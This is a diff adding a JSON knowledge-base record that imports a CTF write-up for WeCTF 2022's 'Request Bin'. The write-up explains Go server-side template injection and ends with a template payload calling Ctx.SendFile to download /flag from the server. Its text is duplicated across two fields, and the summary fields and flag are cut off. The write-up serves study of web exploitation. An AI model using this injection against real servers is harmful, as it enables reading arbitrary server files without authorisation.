@@ -1,0 +1,181 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "challenge",
+  "search_visibility": "evidence",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "challenge",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {
+    "event": "WeCTF 2022",
+    "task": "Request Bin",
+    "tags": [
+      "golang",
+      "ssti"
+    ],
+    "team": "PwnProphecy",
+    "original_url": "https://github.com/PwnProphecy/ctf/blob/main/wectf-2022/RequestBin.md"
+  },
+  "quality_flags": [
+    "ctftime_import",
+    "full_text",
+    "untrusted_external_content"
+  ],
+  "id": "ctftime-2022-34359",
+  "technique_id": "TECH-63F3C81B6FCA211E",
+  "name": "Request Bin — WeCTF 2022",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "general",
+  "platform": "",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "Request Bin Request Bin The challenge starts with a simple page where you can insert your custom format for your access.log output. Each time you submit a format template, it will generate a custom endpoint for your request where you can see your format in action. Such an endpoint looks like this: /logs/jscEcebayJ The exploit exists in the Golang templating, which results in a classic SSTI. It is not as powerful as a python-flask SSTI but it can be used if the right variables are passed to our t",
+  "concept": "Request Bin Request Bin The challenge starts with a simple page where you can insert your custom format for your access.log output. Each time you submit a format template, it will generate a custom endpoint for your request where you can see your format in action. Such an endpoint looks like this: /logs/jscEcebayJ The exploit exists in the Golang templating, which results in a classic SSTI. It is not as powerful as a python-flask SSTI but it can be used if the right variables are passed to our t",
+  "objective": "Request Bin Request Bin The challenge starts with a simple page where you can insert your custom format for your access.log output. Each time you submit a format template, it will generate a custom endpoint for your request where you can see your format in action. Such an endpoint looks like this: /logs/jscEcebayJ The exploit exists in the Golang templating, which results in a classic SSTI. It is not as powerful as a python-flask SSTI but it can be used if the right variables are passed to our t",
+  "prerequisites": [],
+  "indicators": [
+    "golang",
+    "ssti"
+  ],
+  "flag_method": {
+    "location": "Writeup",
+    "format": "event-specific"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ctftime/2022",
+    "url": "https://ctftime.org/writeup/34359",
+    "author": "PwnProphecy",
+    "license": "respective authors",
+    "path": "writeup/34359",
+    "retrieved_at": "2026-11-29T00:00:00+00:00",
+    "content_sha256": "6ff933de60b55eaa91a56297f9d307c5d8aaf7d87ff34d55ff7e6ceea08dbdd4",
+    "usage_note": "Imported from CTFtime for local study; original writeup remains under its author terms.",
+    "source_urls": [
+      "https://ctftime.org/writeup/34359",
+      "https://github.com/PwnProphecy/ctf/blob/main/wectf-2022/RequestBin.md"
+    ]
+  },
+  "source_urls": [
+    "https://ctftime.org/writeup/34359",
+    "https://github.com/PwnProphecy/ctf/blob/main/wectf-2022/RequestBin.md"
+  ],
+  "source_repository": "ctftime/2022",
+  "author": "PwnProphecy",
+  "license": "respective authors",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Imported from CTFtime; not independently executed.",
+    "evidence": "",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-11-29T00:00:00+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Imported from CTFtime; tags are author-supplied and the writeup was not independently reproduced.",
+  "when": {
+    "signals": [
+      "Request Bin",
+      "WeCTF 2022",
+      "golang",
+      "ssti"
+    ],
+    "services": [],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "step-1",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Request Bin",
+      "action": "The challenge starts with a simple page where you can insert your custom format for your access.log output. Each time you submit a format template, it will generate a custom endpoint for your request where you can see your format in action.\n\nSuch an endpoint looks like this: `/logs/jscEcebayJ`\n\nThe exploit exists in the Golang templating, which results in a classic SSTI. It is not as powerful as a python-flask SSTI but it can be used if the right variables are passed to our template.\n\nA normal template looks like this in golang:\n\n```go data := struct { Title string }{\"test title\"} et, err := template.New(\"example\").Parse(\"{{ .Title }}\") if err != nil { panic(err) } err = et.Execute(os.Stdout, data) ```\n\nWhich will print `test title`. So far nothing new, we can access variables which we pass to the templating mechanism. But the go templates can go even further, it's possible to call public functions of the passed variable struct.\n\nA public function can be detected by the first character in the name of the function. If it's uppercase, it's public. If it's lowercase, it's private. A function for a struct can be found in the following format:\n\n```golang type Example struct { Title string } func (rp *Example) TestPublicFunction() {\n\n} func (rp *Example) testPrivateFunction() {\n\n} ```\n\nBut there are some limitations to the calling of such functions. The function needs to fit specific criteria. It needs to return one value and an optional error. Example, what is possible:\n\n```golang type Example struct { Title string }\n\nfunc (rp *Example) TestPublicFunction() { // Not Possible ... } func (rp *Example) TestPublicFunction() error { // Possible ... } func (rp *Example) TestPublicFunction() int { // Possible ... } func (rp *Example) TestPublicFunction() (int, error) { // Possible ... } func (rp *Example) TestPublicFunction() (int, int, error) { // Not Possible ... } ```\n\nAfter it is clear what is in the scope, we need to find out what object/struct is passed to the templating. We found out to run it locally and try a variable argument which can't exist.\n\n```html {{ .PwnProphecy1234 }} ```\n\nAnd we will see in our logs that we got the following error:\n\n``` accesslog: template: :1:3: executing \"\" at : can't evaluate field PwnProphecy1234 in type *accesslog.Log ```\n\nSo we know that we have the struct `accesslog.Log` in front of us. Now let's see what variables and functions are around.\n\nVariables: ``` Logger *AccessLog `json:\"-\" yaml:\"-\" toml:\"-\"` Now time.Time `json:\"-\" yaml:\"-\" toml:\"-\"` TimeFormat string `json:\"-\" yaml:\"-\" toml:\"-\"` Timestamp int64 `json:\"timestamp\" csv:\"timestamp\"` Latency time.Duration `json:\"latency\" csv:\"latency\"` Code int `json:\"code\" csv:\"code\"` Method string `json:\"method\" csv:\"method\"` Path string `json:\"path\" csv:\"path\"` IP string `json:\"ip,omitempty\" csv:\"ip,omitempty\"` Query []memstore.StringEntry `json:\"query,omitempty\" csv:\"query,omitempty\"` PathParams memstore.Store `json:\"params,omitempty\" csv:\"params,omitempty\"` Fields memstore.Store `json:\"fields,omitempty\" csv:\"fields,omitempty\"` Request string `json:\"request,omitempty\" csv:\"request,omitempty\"` Response string `json:\"response,omitempty\" csv:\"response,omitempty\"` BytesReceived int `json:\"bytes_received,omitempty\" csv:\"bytes_received,omitempty\"` BytesSent int `json:\"bytes_sent,omitempty\" csv:\"bytes_sent,omitempty\"` Ctx *context.Context `json:\"-\" yaml:\"-\" toml:\"-\"` ```\n\nFunctions: ``` func (l *Log) Clone() Log func (l *Log) RequestValuesLine() string func (l *Log) BytesReceivedLine() string func (l *Log) BytesSentLine() string ```\n\nAfter a brief experiment, we can see that most variable types have no effect; strings, ints, and so on. The list of functions is also not useful, so we concentrate on the variables and their functions.\n\nAfter a reduction of the variables, we have the following left:\n\n``` Logger *AccessLog `json:\"-\" yaml:\"-\" toml:\"-\"` Query []memstore.StringEntry `json:\"query,omitempty\" csv:\"query,omitempty\"` PathParams memstore.Store `json:\"params,omitempty\" csv:\"params,omitempty\"` Fields memstore.Store `json:\"fields,omitempty\" csv:\"fields,omitempty\"` Ctx *context.Context `json:\"-\" yaml:\"-\" toml:\"-\"` ```\n\nNow the time-consuming task was to iterate over the types and find out what functions and variables they contained. To reduce the size of the writeup, we can say we reduced the possibility of an attack to the following struct:\n\n``` Ctx *context.Context ```\n\nThis variable/struct contains a function:\n\n``` func (ctx *Context) SendFile(src string, destName string) error ```\n\nwhich is used to send a file from the server to the client. This can be used to extract the flag.\n\nWe can build it in our Golang template once we know the entire call path `Ctx-> SendFile`.\n\n``` {{ .Ctx.SendFile \"/flag\" \"result.txt\"}} ```\n\nWhen we put that into the form and submit it, we get a download of /flag which contains the flag according to the dockerimage:\n\n``` we{f3ae92c8-0d8d-4072-ae37-ca3717842238@N3verTh0ug",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "step-1",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Request Bin",
+      "action": "The challenge starts with a simple page where you can insert your custom format for your access.log output. Each time you submit a format template, it will generate a custom endpoint for your request where you can see your format in action.\n\nSuch an endpoint looks like this: `/logs/jscEcebayJ`\n\nThe exploit exists in the Golang templating, which results in a classic SSTI. It is not as powerful as a python-flask SSTI but it can be used if the right variables are passed to our template.\n\nA normal template looks like this in golang:\n\n```go data := struct { Title string }{\"test title\"} et, err := template.New(\"example\").Parse(\"{{ .Title }}\") if err != nil { panic(err) } err = et.Execute(os.Stdout, data) ```\n\nWhich will print `test title`. So far nothing new, we can access variables which we pass to the templating mechanism. But the go templates can go even further, it's possible to call public functions of the passed variable struct.\n\nA public function can be detected by the first character in the name of the function. If it's uppercase, it's public. If it's lowercase, it's private. A function for a struct can be found in the following format:\n\n```golang type Example struct { Title string } func (rp *Example) TestPublicFunction() {\n\n} func (rp *Example) testPrivateFunction() {\n\n} ```\n\nBut there are some limitations to the calling of such functions. The function needs to fit specific criteria. It needs to return one value and an optional error. Example, what is possible:\n\n```golang type Example struct { Title string }\n\nfunc (rp *Example) TestPublicFunction() { // Not Possible ... } func (rp *Example) TestPublicFunction() error { // Possible ... } func (rp *Example) TestPublicFunction() int { // Possible ... } func (rp *Example) TestPublicFunction() (int, error) { // Possible ... } func (rp *Example) TestPublicFunction() (int, int, error) { // Not Possible ... } ```\n\nAfter it is clear what is in the scope, we need to find out what object/struct is passed to the templating. We found out to run it locally and try a variable argument which can't exist.\n\n```html {{ .PwnProphecy1234 }} ```\n\nAnd we will see in our logs that we got the following error:\n\n``` accesslog: template: :1:3: executing \"\" at : can't evaluate field PwnProphecy1234 in type *accesslog.Log ```\n\nSo we know that we have the struct `accesslog.Log` in front of us. Now let's see what variables and functions are around.\n\nVariables: ``` Logger *AccessLog `json:\"-\" yaml:\"-\" toml:\"-\"` Now time.Time `json:\"-\" yaml:\"-\" toml:\"-\"` TimeFormat string `json:\"-\" yaml:\"-\" toml:\"-\"` Timestamp int64 `json:\"timestamp\" csv:\"timestamp\"` Latency time.Duration `json:\"latency\" csv:\"latency\"` Code int `json:\"code\" csv:\"code\"` Method string `json:\"method\" csv:\"method\"` Path string `json:\"path\" csv:\"path\"` IP string `json:\"ip,omitempty\" csv:\"ip,omitempty\"` Query []memstore.StringEntry `json:\"query,omitempty\" csv:\"query,omitempty\"` PathParams memstore.Store `json:\"params,omitempty\" csv:\"params,omitempty\"` Fields memstore.Store `json:\"fields,omitempty\" csv:\"fields,omitempty\"` Request string `json:\"request,omitempty\" csv:\"request,omitempty\"` Response string `json:\"response,omitempty\" csv:\"response,omitempty\"` BytesReceived int `json:\"bytes_received,omitempty\" csv:\"bytes_received,omitempty\"` BytesSent int `json:\"bytes_sent,omitempty\" csv:\"bytes_sent,omitempty\"` Ctx *context.Context `json:\"-\" yaml:\"-\" toml:\"-\"` ```\n\nFunctions: ``` func (l *Log) Clone() Log func (l *Log) RequestValuesLine() string func (l *Log) BytesReceivedLine() string func (l *Log) BytesSentLine() string ```\n\nAfter a brief experiment, we can see that most variable types have no effect; strings, ints, and so on. The list of functions is also not useful, so we concentrate on the variables and their functions.\n\nAfter a reduction of the variables, we have the following left:\n\n``` Logger *AccessLog `json:\"-\" yaml:\"-\" toml:\"-\"` Query []memstore.StringEntry `json:\"query,omitempty\" csv:\"query,omitempty\"` PathParams memstore.Store `json:\"params,omitempty\" csv:\"params,omitempty\"` Fields memstore.Store `json:\"fields,omitempty\" csv:\"fields,omitempty\"` Ctx *context.Context `json:\"-\" yaml:\"-\" toml:\"-\"` ```\n\nNow the time-consuming task was to iterate over the types and find out what functions and variables they contained. To reduce the size of the writeup, we can say we reduced the possibility of an attack to the following struct:\n\n``` Ctx *context.Context ```\n\nThis variable/struct contains a function:\n\n``` func (ctx *Context) SendFile(src string, destName string) error ```\n\nwhich is used to send a file from the server to the client. This can be used to extract the flag.\n\nWe can build it in our Golang template once we know the entire call path `Ctx-> SendFile`.\n\n``` {{ .Ctx.SendFile \"/flag\" \"result.txt\"}} ```\n\nWhen we put that into the form and submit it, we get a download of /flag which contains the flag according to the dockerimage:\n\n``` we{f3ae92c8-0d8d-4072-ae37-ca3717842238@N3verTh0ug",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [
+    {
+      "kind": "source_import",
+      "source_url": "https://ctftime.org/writeup/34359",
+      "name": "Request Bin",
+      "validation_status": "imported",
+      "action": "review_source_import",
+      "at": "2026-11-29T00:00:00+00:00",
+      "note": "CTFtime 2022 writeup imported; tags and content need review before promotion."
+    }
+  ],
+  "created_at": "2026-11-29T10:26:21.487391+00:00",
+  "updated_at": "2026-11-29T10:26:21.487411+00:00"
+}
